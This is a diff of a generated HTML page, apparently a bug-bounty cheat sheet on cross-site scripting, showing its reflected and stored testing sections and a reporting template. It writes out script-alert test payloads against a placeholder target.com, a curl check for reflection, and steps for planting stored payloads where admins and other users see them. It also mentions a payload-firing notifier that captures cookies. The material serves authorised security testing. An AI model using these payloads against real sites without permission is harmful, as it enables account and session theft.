 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);">&lt;!-- </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Generates payload, notifies you when it fires with screenshot + cookies</span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"> --&gt;</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org07197b9" class="outline-2">
-<h2 id="org07197b9">8. Stored vs Reflected — Testing Approach</h2>
-<div class="outline-text-2" id="text-org07197b9">
+<div id="outline-container-org5a2631e" class="outline-2">
+<h2 id="org5a2631e">8. Stored vs Reflected — Testing Approach</h2>
+<div class="outline-text-2" id="text-org5a2631e">
 </div>
-<div id="outline-container-org1e7e8b1" class="outline-3">
-<h3 id="org1e7e8b1">Reflected</h3>
-<div class="outline-text-3" id="text-org1e7e8b1">
+<div id="outline-container-org97ca8f9" class="outline-3">
+<h3 id="org97ca8f9">Reflected</h3>
+<div class="outline-text-3" id="text-org97ca8f9">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_20788e201099422b840fd0cda39ea006>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_57ca1e5c478244509894222c1531c14e>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_20788e201099422b840fd0cda39ea006=document.querySelector('button[name=btn_20788e201099422b840fd0cda39ea006]');
-copyBtnbtn_20788e201099422b840fd0cda39ea006.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Inject in URL parameter — test in browser\nhttps://target.com/search?q=<script>alert(1)</script>\n\n# Or via curl — look for unescaped payload in response\ncurl -s \"https://target.com/search?q=<script>alert(1)</script>\" | grep -i \"script\"\n`);copyBtnbtn_20788e201099422b840fd0cda39ea006.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_20788e201099422b840fd0cda39ea006.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_57ca1e5c478244509894222c1531c14e=document.querySelector('button[name=btn_57ca1e5c478244509894222c1531c14e]');
+copyBtnbtn_57ca1e5c478244509894222c1531c14e.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Inject in URL parameter — test in browser\nhttps://target.com/search?q=<script>alert(1)</script>\n\n# Or via curl — look for unescaped payload in response\ncurl -s \"https://target.com/search?q=<script>alert(1)</script>\" | grep -i \"script\"\n`);copyBtnbtn_57ca1e5c478244509894222c1531c14e.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_57ca1e5c478244509894222c1531c14e.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Inject in URL parameter &#8212; test in browser
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Inject in URL parameter &#8212; test in browser
 </span>https://target.com/search?<span style="color: var(--clr-variable); background-color: var(--bg-variable);">q</span>=&lt;script&gt;alert(1)&lt;/script&gt;
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Or via curl &#8212; look for unescaped payload in response
 </span>curl -s <span style="color: var(--clr-string); background-color: var(--bg-string);">"https://target.com/search?q=&lt;script&gt;alert(1)&lt;/script&gt;"</span> | grep -i <span style="color: var(--clr-string); background-color: var(--bg-string);">"script"</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgf0534ec" class="outline-3">
-<h3 id="orgf0534ec">Stored</h3>
-<div class="outline-text-3" id="text-orgf0534ec">
+<div id="outline-container-org399ab33" class="outline-3">
+<h3 id="org399ab33">Stored</h3>
+<div class="outline-text-3" id="text-org399ab33">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_f8848c034172411b8f93ac8310a41b93>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_c4279190c036432fad7d2302cc69e367>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_f8848c034172411b8f93ac8310a41b93=document.querySelector('button[name=btn_f8848c034172411b8f93ac8310a41b93]');
-copyBtnbtn_f8848c034172411b8f93ac8310a41b93.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`1. Submit payload in any stored input: comment, profile, name, bio\n2. Navigate to where that input is rendered\n3. Check if payload executes\n4. Test inputs rendered for OTHER users — highest impact\n   (admin panels, public profiles, comment sections)\n`);copyBtnbtn_f8848c034172411b8f93ac8310a41b93.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f8848c034172411b8f93ac8310a41b93.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_c4279190c036432fad7d2302cc69e367=document.querySelector('button[name=btn_c4279190c036432fad7d2302cc69e367]');
+copyBtnbtn_c4279190c036432fad7d2302cc69e367.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`1. Submit payload in any stored input: comment, profile, name, bio\n2. Navigate to where that input is rendered\n3. Check if payload executes\n4. Test inputs rendered for OTHER users — highest impact\n   (admin panels, public profiles, comment sections)\n`);copyBtnbtn_c4279190c036432fad7d2302cc69e367.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c4279190c036432fad7d2302cc69e367.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-text">1. Submit payload in any stored input: comment, profile, name, bio
+<pre class="src src-text"><code>1. Submit payload in any stored input: comment, profile, name, bio
 2. Navigate to where that input is rendered
 3. Check if payload executes
 4. Test inputs rendered for OTHER users &#8212; highest impact
    (admin panels, public profiles, comment sections)
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
 </div>
-<div id="outline-container-orgaf279ec" class="outline-2">
-<h2 id="orgaf279ec">9. Reporting Template</h2>
-<div class="outline-text-2" id="text-orgaf279ec">
+<div id="outline-container-org57b539e" class="outline-2">
+<h2 id="org57b539e">9. Reporting Template</h2>
+<div class="outline-text-2" id="text-org57b539e">
 <p>
 <b>Classification:</b> Cross-Site Scripting (XSS) — Reflected / Stored / DOM
 </p>
@@ -1499,7 +1499,7 @@ theft, and actions on behalf of the victim.
 <p>
 <b>Evidence:</b>
 </p>
-<pre class="example" id="orgbf19ab0">
+<pre class="example" id="orgc2eabcc">
 GET /search?q=&lt;script&gt;alert(document.domain)&lt;/script&gt; HTTP/1.1
 
 HTTP/1.1 200 OK
@@ -1522,9 +1522,9 @@ client-side validation alone</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-orge1209d1" class="outline-2">
-<h2 id="orge1209d1">Tips</h2>
-<div class="outline-text-2" id="text-orge1209d1">
+<div id="outline-container-org9f82c56" class="outline-2">
+<h2 id="org9f82c56">Tips</h2>
+<div class="outline-text-2" id="text-org9f82c56">
 <ul class="org-ul">
 <li>Always check where the input lands in the source before picking
 a payload — wrong context = no execution</li>
